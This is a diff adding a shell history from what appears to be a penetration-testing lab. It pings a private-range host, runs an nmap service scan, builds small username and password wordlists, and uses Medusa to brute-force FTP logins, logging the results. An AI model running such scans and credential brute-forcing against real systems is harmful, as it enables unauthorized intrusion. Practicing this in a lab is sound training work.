@@ -1,0 +1,8 @@
+    1  ping -c 3 192.168.56.101
+    2  telnet
+    3  ping -c 3 192.168.56.101
+    4  nmap -sV -p 21,22,80,445,139 192.168.56.101
+    5  mkdir -p ~/lab-medusa/ftp && cd ~/lab-medusa/ftp\n\ncat << 'EOF' > users.txt\nmsfadmin\nadmin\nftp\nuser\ntest\nEOF\n\ncat << 'EOF' > passwords.txt\nmsfadmin\n123456\npassword\nadmin\n1234\nEOF
+    6  medusa -h 192.168.56.102 -U users.txt -P passwords.txt -M ftp -t 4 -O ftp_medusa.log
+    7  medusa -h 192.168.56.101 -U users.txt -P passwords.txt -M ftp -t 4 -O ftp_medusa.log
+    8  cat ftp_medusa.log\nftp 192.168.56.101
